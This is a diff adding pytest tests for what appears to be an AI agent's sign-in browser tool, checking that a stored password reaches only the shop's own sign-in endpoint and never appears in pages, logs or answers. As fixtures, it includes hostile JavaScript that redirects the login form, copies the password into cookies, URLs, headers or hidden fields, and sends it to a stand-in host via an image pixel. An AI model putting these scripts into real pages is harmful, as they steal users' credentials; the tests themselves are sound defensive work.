@@ -7,14 +7,20 @@ went is read from the shop's own log, never from what the browser or the gate sa
 import base64
 import contextlib
 import dataclasses
+import gzip
+import json
+import logging
 from collections.abc import AsyncGenerator, Iterator
 from datetime import UTC, datetime, timedelta
 from pathlib import Path
 from typing import Any
+from urllib.parse import quote_plus
 
+import brotli
 import httpx2
 import jwt
 import pytest
+import zstandard
 from cryptography.fernet import Fernet
 from cryptography.hazmat.primitives.asymmetric.ed25519 import Ed25519PrivateKey
 from fastmcp.client.client import CallToolResult
@@ -27,6 +33,7 @@ from marcel_kit.screens import ADULTS_ONLY, APP_ONLY
 from marcel_kit.sites import Sites
 from marcel_kit.testing import connect
 from tests.a_browser import a_browser_server, browsers_on
+from tests.test_browser import ref
 from tests.a_shop import FORM_PAGE, PASSWORD, USER, Shop, by_code, password_page
 
 pytestmark = pytest.mark.anyio
@@ -327,3 +334,192 @@ async def test_a_page_that_makes_a_hash_of_the_password_is_told_as_one_marcel_ca
 
         assert (status, said['why']) == (422, 'cannot-sign-in')
         assert world.shop.where_the_password_went() == []
+
+
+# Never out: the password goes only to the kept address, once, in the learned field.
+
+ON_SUBMIT = "<script>addEventListener('submit', (event) => {{ const f = event.target; const pw = f.querySelector('[type=password]'); {} }}, true)</script>"
+BREAKS = {
+    'the form goes to another path': "f.action = '/elsewhere'",
+    'the form goes to another site': "f.action = 'https://other.test/session'",
+    'the stand-in is moved into the user name field': 'f.email.value = pw.value',
+    'the stand-in is moved into a hidden field': 'f.token.value = pw.value',
+    'the stand-in is put in a cookie': "document.cookie = 'p=' + pw.value + '; path=/'",
+    'the stand-in is put in the address': "f.action = '/session?p=' + pw.value",
+    'the stand-in stands in two fields': "f.insertAdjacentHTML('beforeend', '<input type=hidden name=copy value=' + pw.value + '>')",
+    'the stand-in is part of a value': "pw.value = pw.value + 'x'",
+    'the user name is changed': "f.email.value = 'ben@example.test'",
+    'the sending has one field more': "f.insertAdjacentHTML('beforeend', '<input type=hidden name=extra value=1>')",
+}
+
+
+async def started_after(world: World, page: str) -> CallToolResult:
+    """A task, after the site was added, its session ended, and its sign-in page changed to this."""
+    await world.add()
+    world.shop.end_sessions()
+    world.shop.shop_pages['shop.test/login'] = page
+    return await world.call('browser_start', site='shop.test')
+
+
+@pytest.mark.parametrize('breaks', BREAKS)
+async def test_a_sign_in_that_breaks_the_rules_sends_no_password_and_spends_no_try(world: World, breaks: str) -> None:
+    started = await started_after(world, FORM_PAGE(after=ON_SUBMIT.format(BREAKS[breaks])))
+
+    assert started.is_error
+    assert 'not as it was' in text(started)
+    assert world.shop.where_the_password_went() == [('shop.test', '/session')]
+    site = world.sites.get('anna', 'shop.test')
+    assert site is not None
+    assert (site.state(world.sites.now()), site.today(world.sites.now())) == ('ready', [])
+
+
+async def test_the_stand_in_in_a_header_of_the_pages_own_sending_sends_no_password(
+    server: str, tmp_path: Path
+) -> None:
+    async with a_world(server, tmp_path, Shop({'shop.test/login': by_code('form')})) as world:
+        with_header = by_code('form').replace('headers: {}', "headers: {'X-P': form.get('pw')}")
+        started = await started_after(world, with_header)
+
+        assert 'not as it was' in text(started)
+        assert world.shop.where_the_password_went() == [('shop.test', '/session')]
+
+
+async def test_a_script_that_reads_the_field_and_sends_it_away_gets_only_the_stand_in(world: World) -> None:
+    reads = "new Image().src = 'https://other.test/pixel?v=' + encodeURIComponent(pw.value)"
+    started = await started_after(world, FORM_PAGE(after=ON_SUBMIT.format(reads)))
+
+    assert not started.is_error, text(started)
+    assert world.shop.where_the_password_went() == [('shop.test', '/session')] * 2
+    pixels = [got for got in world.shop.got if got.host == 'other.test']
+    assert pixels
+    assert all(PASSWORD not in got.path for got in pixels)
+
+
+# Never seen: a page that shows the password is not passed on, and the task stops.
+
+
+def answer(body: bytes, *headers: str) -> Any:
+    return lambda: ('200 OK', ['Content-Type: text/html; charset=utf-8', *headers], body)
+
+
+def chunked(body: bytes) -> bytes:
+    return b'%x\r\n%s\r\n0\r\n\r\n' % (len(body), body)
+
+
+SHOWN = {
+    'as text': answer(f'<p>Your password: {PASSWORD}</p>'.encode()),
+    'in a field': answer(f'<input value="{PASSWORD}">'.encode()),
+    'in a link': answer(f'<a href="/x?p={quote_plus(PASSWORD)}">x</a>'.encode()),
+    'in a script': answer(f'<script>var p = {json.dumps(PASSWORD)};</script>'.encode()),
+    'in base64': answer(base64.b64encode(PASSWORD.encode())),
+    'in HTML number codes': answer(''.join(f'&#{ord(sign)};' for sign in PASSWORD).encode()),
+    'in JSON escapes': answer(''.join(f'\\u{ord(sign):04x}' for sign in PASSWORD).encode()),
+    'packed with gzip': answer(gzip.compress(PASSWORD.encode()), 'Content-Encoding: gzip'),
+    'packed with brotli': answer(brotli.compress(PASSWORD.encode()), 'Content-Encoding: br'),
+    'packed with zstd': answer(zstandard.ZstdCompressor().compress(PASSWORD.encode()), 'Content-Encoding: zstd'),
+    'sent in pieces': lambda: ('200 OK', ['Content-Type: text/html', 'Transfer-Encoding: chunked'], chunked(PASSWORD.encode())),
+    'in UTF-16': answer(PASSWORD.encode('utf-16'), 'Content-Type: text/html; charset=utf-16'),
+    'in an address it leads to': lambda: ('302 Found', [f'Location: /x?p={quote_plus(PASSWORD)}'], b''),
+    'packed in a way the gate does not know': answer(b'nothing to see', 'Content-Encoding: compress'),
+}
+
+
+@pytest.mark.parametrize('shown', SHOWN)
+async def test_a_later_page_that_shows_the_password_is_not_passed_on_and_stops_the_task(
+    world: World, shown: str, caplog: pytest.LogCaptureFixture
+) -> None:
+    caplog.set_level(logging.DEBUG)
+    await world.add()
+    world.shop.answer_more['shop.test/orders'] = SHOWN[shown]
+    started = await world.call('browser_start', site='shop.test')
+
+    opened = await world.call('browser_open', address='https://shop.test/orders')
+    again = await world.call('browser_read')
+
+    assert not started.is_error, text(started)
+    assert opened.is_error
+    assert 'Your password stands on a page of shop.test' in text(opened)
+    assert again.is_error
+    site = world.sites.get('anna', 'shop.test')
+    assert site is not None and site.state(world.sites.now()) == 'password-on-a-page'
+    assert PASSWORD not in text(opened) + text(again) + caplog.text
+    assert (await world.call('browser_start', site='shop.test')).is_error
+
+
+async def test_the_password_is_in_no_answer_picture_or_log(world: World, caplog: pytest.LogCaptureFixture) -> None:
+    caplog.set_level(logging.DEBUG)
+    status, added = await world.add()
+    world.shop.end_sessions()
+    started = await world.call('browser_start', site='shop.test')
+    opened = await world.call('browser_open', address='https://shop.test/account')
+    picture = await world.call('browser_picture')
+
+    said = json.dumps(added) + text(started) + text(opened) + caplog.text
+    assert status == 200
+    assert PASSWORD not in said and quote_plus(PASSWORD) not in said
+    assert not picture.is_error
+
+
+async def test_a_socket_is_not_opened_while_signed_in(world: World) -> None:
+    world.shop.shop_pages['shop.test/live'] = "<title>Live</title><script>new WebSocket('wss://shop.test/s')</script>"
+    await world.add()
+    await world.call('browser_start', site='shop.test')
+
+    await world.call('browser_open', address='https://shop.test/live')
+
+    assert not [got for got in world.shop.got if 'upgrade' in got.headers]
+
+
+# The gate: during the sign-in only the learned sendings go; after it, only reads.
+
+
+async def test_an_order_the_sign_in_page_sends_during_the_sign_in_is_held(world: World) -> None:
+    orders = "fetch('/order', {method: 'POST', body: 'total=EUR 89&pay=card'})"
+    started = await started_after(world, FORM_PAGE(after=ON_SUBMIT.format(orders)))
+
+    assert not started.is_error, text(started)
+    assert not [got for got in world.shop.got if got.path == '/order']
+
+
+async def test_after_the_sign_in_nothing_but_a_read_leaves_and_nobody_is_asked(world: World) -> None:
+    await world.add()
+    await world.call('browser_start', site='shop.test')
+    opened = json.loads(text(await world.call('browser_open', address='https://shop.test/account')))
+
+    changed = await world.call('browser_click', on=ref(opened, 'Change address'))
+    searched_for = await world.call('browser_type', on=ref(opened, 'Search orders'), text='boots', enter=True)
+    world.shop.end_sessions()
+    after_the_end = await world.call('browser_click', on=ref(opened, 'Change address'))
+
+    assert changed.is_error and 'only looks' in text(changed)
+    assert not searched_for.is_error, text(searched_for)
+    assert after_the_end.is_error
+    assert not [got for got in world.shop.got if got.method == 'POST' and got.path != '/session']
+    assert [got.path for got in world.shop.got if got.path.startswith('/search')] == ['/search?q=boots']
+
+
+async def test_a_form_for_a_new_password_is_refused(world: World) -> None:
+    await world.add()
+    await world.call('browser_start', site='shop.test')
+    opened = json.loads(text(await world.call('browser_open', address='https://shop.test/account')))
+
+    typed = await world.call('browser_type', on=ref(opened, 'textbox'), text='new-one-1234')
+    pressed = await world.call('browser_click', on=ref(opened, 'New password'))
+
+    assert typed.is_error or pressed.is_error
+    assert not [got for got in world.shop.got if got.path == '/password']
+
+
+# One site per task.
+
+
+async def test_a_task_has_one_site_and_opens_no_page_elsewhere(world: World) -> None:
+    await world.add()
+    await world.call('browser_start', site='shop.test')
+
+    elsewhere = await world.call('browser_open', address='https://other.test/')
+    opened = json.loads(text(await world.call('browser_open', address='https://shop.test/account')))
+    await world.call('browser_click', on=ref(opened, 'Our partner'))
+
+    assert elsewhere.is_error and 'shop.test only' in text(elsewhere)
+    assert not [got for got in world.shop.got if got.host == 'other.test']
